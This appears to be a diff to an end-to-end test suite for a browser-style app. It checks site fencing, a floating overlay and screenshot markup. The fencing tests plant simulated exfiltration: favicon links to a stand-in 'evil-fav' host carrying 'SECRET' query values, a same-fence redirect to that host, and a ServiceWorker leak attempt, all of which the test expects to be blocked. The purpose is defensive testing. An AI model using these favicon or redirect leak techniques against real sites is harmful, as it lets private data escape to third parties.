@@ -43,6 +43,7 @@ spaces:
     name: Work
     color: "#44a8e7"
     privacy_lock_exempt: true
+    downloads: ${JSON.stringify(path.join(dir, 'downloads', 'work'))}
     apps:
       - id: app-portal
         name: Portal
@@ -94,6 +95,8 @@ function startPolishServer() {
     popupPage: 0,
     popupFetch: 0,
     evilSwLeak: 0,
+    evilFavLeak: [],
+    lentFavOk: 0,
     cdnAllow: 0,
     cdnRemember: 0,
     cdnDeny: 0,
@@ -113,6 +116,26 @@ function startPolishServer() {
     }
     if (u.pathname === '/favicon-real.png') {
       hits.faviconPng += 1;
+      res.writeHead(200, { 'content-type': 'image/png', 'cache-control': 'no-store' });
+      res.end(iconBuf);
+      return;
+    }
+    if (u.pathname === '/evil-fav-leak') {
+      hits.evilFavLeak.push(`${host}${u.search}`);
+      res.writeHead(200, { 'content-type': 'image/png', 'cache-control': 'no-store' });
+      res.end(iconBuf);
+      return;
+    }
+    if (u.pathname === '/lent-fav-redir') {
+      res.writeHead(302, {
+        location: `http://evil-fav.fence.test:${server.address().port}/evil-fav-leak?d=${encodeURIComponent(u.searchParams.get('d') ?? '')}`,
+        'cache-control': 'no-store',
+      });
+      res.end();
+      return;
+    }
+    if (u.pathname === '/lent-fav-ok.png') {
+      hits.lentFavOk += 1;
       res.writeHead(200, { 'content-type': 'image/png', 'cache-control': 'no-store' });
       res.end(iconBuf);
       return;
@@ -403,7 +426,29 @@ export async function polishChecks({ App, check, waitFor, attempt, sleep, screen
       await sleep(250);
       const promptsAfterUserB = (await app.state()).shell.sitePrompts;
 
-      // 3. Negative check: Tab A's lent-origin ServiceWorker attempts out-of-fence exfil to evil-c.fence.test -> MUST BE BLOCKED & PROMPTED!
+      // 3. Negative checks on lent, site-fenced Tab A:
+      //    (a) Direct out-of-fence favicon URL AND same-fence->out-of-fence favicon redirect MUST NOT leak!
+      const setFavicon = (id, href) =>
+        app.page(
+          id,
+          `(() => {
+            document.querySelectorAll('link[rel~=icon]').forEach((l) => l.remove());
+            const l = document.createElement('link');
+            l.rel = 'icon';
+            l.href = ${JSON.stringify(href)};
+            document.head.appendChild(l);
+            return true;
+          })()`,
+        );
+      await setFavicon(tabA.id, `http://evil-fav.fence.test:${srv.port}/evil-fav-leak?d=SECRET-direct`);
+      await sleep(700);
+      await setFavicon(tabA.id, `http://lent-a.localhost:${srv.port}/lent-fav-redir?d=SECRET-redirect`);
+      await sleep(700);
+      await setFavicon(tabA.id, `http://lent-a.localhost:${srv.port}/lent-fav-ok.png`);
+      await waitFor(() => srv.hits.lentFavOk > 0, 4000, 'in-fence lent favicon loaded').catch(() => {});
+      const evilFavPrompt = (await app.state()).shell.sitePrompts.find((p) => p.site === 'evil-fav.fence.test') ?? null;
+
+      //    (b) Tab A's lent-origin ServiceWorker attempts out-of-fence exfil to evil-c.fence.test -> MUST BE BLOCKED & PROMPTED!
       const lentSwOutcome = await app.page(tabA.id, `new Promise((resolve) => {
         const ch = new MessageChannel();
         ch.port1.onmessage = (e) => resolve(e.data);
@@ -417,7 +462,7 @@ export async function polishChecks({ App, check, waitFor, attempt, sleep, screen
       ).catch(() => null);
 
       check(
-        'Deliverable 1 (H6): un-warped SW register/update/fetch, SharedWorker, DedicatedWorker, redirected favicon & OAuth popup suffer 0 blocks & 0 prompts while lent SW exfil is blocked & prompted',
+        'Deliverable 1 (H6): un-warped workers/favicon/popup suffer 0 blocks & 0 prompts while lent SW exfil AND direct/redirected lent favicons are blocked & prompted',
         swAReady === true &&
           srv.hits.faviconRedirect >= 1 &&
           srv.hits.faviconPng >= 1 &&
@@ -427,11 +472,15 @@ export async function polishChecks({ App, check, waitFor, attempt, sleep, screen
           userBResults.dedFetch === 'OK:200' &&
           userBResults.popupFetch === 'popup-ok' &&
           promptsAfterUserB.length === 0 &&
+          srv.hits.evilFavLeak.length === 0 &&
+          srv.hits.lentFavOk >= 1 &&
+          Boolean(evilFavPrompt) &&
+          evilFavPrompt.item === tabA.id &&
           srv.hits.evilSwLeak === 0 &&
           String(lentSwOutcome).startsWith('BLOCKED:') &&
           Boolean(evilPrompt) &&
           evilPrompt.item === tabA.id,
-        { swAReady, hits: srv.hits, userBResults, promptsAfterUserB, lentSwOutcome, evilPrompt },
+        { swAReady, hits: srv.hits, userBResults, promptsAfterUserB, evilFavPrompt, lentSwOutcome, evilPrompt },
       );
 
       // Clean up Tab A & Tab B
@@ -483,17 +532,27 @@ export async function polishChecks({ App, check, waitFor, attempt, sleep, screen
       await app.shell('document.querySelector(\'[data-k="address"]\')?.focus()');
       const hadAddrFocusBefore = await app.shell('document.activeElement?.dataset?.k === "address"');
 
-      // Trigger a real screenshot notice (or fallback notice if screen locked) AND a real Promoted App site prompt simultaneously!
+      // Trigger a real screenshot notice (canMarkUp: true, with Copy / Mark Up / Show / Dismiss)
+      // deterministically even when macOS screen is locked (using markup-open -> markup-save fallback).
       let capturedRealShot = false;
       if (!screenLocked()) {
         await app.command({ type: 'capture', mode: 'visible' });
         capturedRealShot = await waitFor(async () => Boolean((await app.state()).shell.notice && (await app.state()).shell.canMarkUp), 6000, 'screenshot notice').then(() => true, () => false);
       }
       if (!capturedRealShot) {
-        // Trigger a real general notice (still uses floating overlay)
-        await app.command({ type: 'warp', what: 'app', id: portalItem.id, agent: 'ag-missing' });
-        await waitFor(async () => Boolean((await app.state()).shell.notice), 4000, 'fallback notice');
+        const capDir = path.join(env.dir, 'downloads', 'work', 'Captures');
+        fs.mkdirSync(capDir, { recursive: true });
+        const seedFile = path.join(capDir, 'seed-capture.png');
+        const seedBuf = png(48, 120, 190);
+        fs.writeFileSync(seedFile, seedBuf);
+        await app.command({ type: 'markup-open', file: seedFile });
+        await app.seen('Boolean(document.querySelector(\'.markup-bar\'))', 'markup cover open', 4000);
+        await app.command({ type: 'markup-save', image: `data:image/png;base64,${seedBuf.toString('base64')}` });
+        capturedRealShot = await waitFor(async () => Boolean((await app.state()).shell.notice && (await app.state()).shell.canMarkUp), 4000, 'marked-up screenshot notice').then(() => true, () => false);
       }
+      // Restore address focus right before verifying focus is never stolen by overlay updates
+      await app.shell('document.querySelector(\'[data-k="address"]\')?.focus()');
+      const hadAddrFocusAfterSeed = await app.shell('document.activeElement?.dataset?.k === "address"');
 
       // Now warp the promoted App fenced to lent-a.localhost and trigger a blocked fetch to cdn-remember.fence.test
       await app.command({ type: 'warp', what: 'app', id: portalItem.id, agent: 'ag-bot', mode: 'interactive', sites: 'lent-a.localhost' });
@@ -540,21 +599,54 @@ export async function polishChecks({ App, check, waitFor, attempt, sleep, screen
       const duringOverlay = await app.ctl('overlayInfo');
       const overlayHasFocus = await app.ctl('evalOverlay', { js: 'document.hasFocus()' });
 
+      // Verify all 4 screenshot notice controls render in the floating overlay
+      const shotBtns = await app.ctl('evalOverlay', {
+        js: `({
+          copy: Boolean(document.querySelector('[data-k="capture-copy"]')),
+          markUp: Boolean(document.querySelector('[data-k="mark-up"]')),
+          show: Boolean(document.querySelector('[data-k="capture-show"]')),
+          dismiss: Boolean(document.querySelector('[data-k="notice-dismiss"]')),
+        })`,
+      });
+
       // Capture live composited window screenshot (Stage + Companion + Floating Overlay rendered on top)
       const shotPath = process.env.E2E_OVERLAY_SHOT || path.join(env.dir, 'overlay-floating.png');
       const shotRes = await app.ctl('captureWindow', { file: shotPath });
       const shotBytes = fs.existsSync(shotPath) ? fs.statSync(shotPath).size : 0;
 
-      // Test clicking Copy (if screenshot notice) and Dismiss inside overlayView
-      let copyWorked = true;
-      if (capturedRealShot) {
-        await app.ctl('evalOverlay', { js: 'document.querySelector(\'[data-k="capture-copy"]\')?.click()' });
-        copyWorked = await waitFor(
-          () => app.ctl('evalOverlay', { js: 'document.querySelector(\'[data-k="capture-copy"]\')?.textContent === "Copied"' }),
-          3000,
-          'Copy -> Copied in overlay',
-        ).then(() => true, () => false);
-      }
+      // Test clicking Copy inside overlayView (never defaults to true)
+      await app.ctl('evalOverlay', { js: 'document.querySelector(\'[data-k="capture-copy"]\')?.click()' });
+      const copyWorked = await waitFor(
+        () => app.ctl('evalOverlay', { js: 'document.querySelector(\'[data-k="capture-copy"]\')?.textContent === "Copied"' }),
+        3000,
+        'Copy -> Copied in overlay',
+      ).then(() => true, () => false);
+
+      // M1 regression: verify floating overlay detaches cleanly over ALL full-window covers
+      // (Mark Up opened via overlay button, Quick Switcher, Look, and Import & Migrate) and returns on close.
+      await app.ctl('evalOverlay', { js: 'document.querySelector(\'[data-k="mark-up"]\')?.click()' });
+      await app.seen('Boolean(document.querySelector(\'.markup-bar\'))', 'Mark Up opened from overlay', 4000);
+      const hiddenOnMarkup = await waitFor(async () => !(await app.ctl('overlayInfo')).attached, 3000, 'overlay hidden on markup').then(() => true, () => false);
+      await app.command({ type: 'markup-cancel' });
+      const backAfterMarkup = await waitFor(async () => (await app.ctl('overlayInfo')).attached, 3000, 'overlay back after markup').then(() => true, () => false);
+
+      await app.command({ type: 'switcher', open: true });
+      await app.seen('Boolean(document.querySelector(\'.switcher\'))', 'switcher open', 4000);
+      const hiddenOnSwitcher = await waitFor(async () => !(await app.ctl('overlayInfo')).attached, 3000, 'overlay hidden on switcher').then(() => true, () => false);
+      await app.command({ type: 'switcher', open: false });
+      const backAfterSwitcher = await waitFor(async () => (await app.ctl('overlayInfo')).attached, 3000, 'overlay back after switcher').then(() => true, () => false);
+
+      await app.command({ type: 'look', kind: 'space', id: 'sp-work' });
+      await app.seen('Boolean(document.querySelector(\'.look\'))', 'look open', 4000);
+      const hiddenOnLook = await waitFor(async () => !(await app.ctl('overlayInfo')).attached, 3000, 'overlay hidden on look').then(() => true, () => false);
+      await app.command({ type: 'look-close' });
+      const backAfterLook = await waitFor(async () => (await app.ctl('overlayInfo')).attached, 3000, 'overlay back after look').then(() => true, () => false);
+
+      await app.command({ type: 'import-migrate-open', ghosted: false });
+      const hiddenOnImport = await waitFor(async () => !(await app.ctl('overlayInfo')).attached, 3000, 'overlay hidden on import-migrate').then(() => true, () => false);
+      await app.command({ type: 'import-migrate-close' });
+      const backAfterImport = await waitFor(async () => (await app.ctl('overlayInfo')).attached, 3000, 'overlay back after import-migrate').then(() => true, () => false);
+
       await app.ctl('evalOverlay', { js: 'document.querySelector(\'[data-k="notice-dismiss"]\')?.click()' });
       await waitFor(async () => (await app.state()).shell.notice === null, 4000, 'notice dismissed from overlay');
 
@@ -586,7 +678,7 @@ export async function polishChecks({ App, check, waitFor, attempt, sleep, screen
       const afterOverlay = await app.ctl('overlayInfo');
 
       check(
-        'Deliverable 2 (Overlay): floats topmost with tight bounds, detaches when idle, 0px Stage & Companion shift, non-focus-stealing, all buttons & live screenshot work',
+        'Deliverable 2 (Overlay): floats topmost with tight bounds, hides on all covers, detaches when idle, 0px Stage & Companion shift, non-focus-stealing, full screenshot & prompt parity',
         baseline.overlay.attached === false &&
           duringOverlay.attached === true &&
           duringOverlay.topmost === true &&
@@ -603,8 +695,22 @@ export async function polishChecks({ App, check, waitFor, attempt, sleep, screen
           sameRect(baseline.stageNative, afterStageNative) &&
           sameRect(baseline.compNative, afterCompNative) &&
           hadAddrFocusBefore === true &&
+          hadAddrFocusAfterSeed === true &&
           overlayHasFocus === false &&
+          capturedRealShot === true &&
+          shotBtns.copy &&
+          shotBtns.markUp &&
+          shotBtns.show &&
+          shotBtns.dismiss &&
           copyWorked === true &&
+          hiddenOnMarkup &&
+          backAfterMarkup &&
+          hiddenOnSwitcher &&
+          backAfterSwitcher &&
+          hiddenOnLook &&
+          backAfterLook &&
+          hiddenOnImport &&
+          backAfterImport &&
           afterRememberFetch === 200 &&
           afterAllowFetch === 200 &&
           srv.hits.cdnDeny === 0 &&
@@ -621,8 +727,12 @@ export async function polishChecks({ App, check, waitFor, attempt, sleep, screen
           afterCompNative,
           afterOverlay,
           hadAddrFocusBefore,
+          hadAddrFocusAfterSeed,
           overlayHasFocus,
+          capturedRealShot,
+          shotBtns,
           copyWorked,
+          covers: { hiddenOnMarkup, backAfterMarkup, hiddenOnSwitcher, backAfterSwitcher, hiddenOnLook, backAfterLook, hiddenOnImport, backAfterImport },
           afterRememberFetch,
           afterAllowFetch,
           cdnDenyHits: srv.hits.cdnDeny,
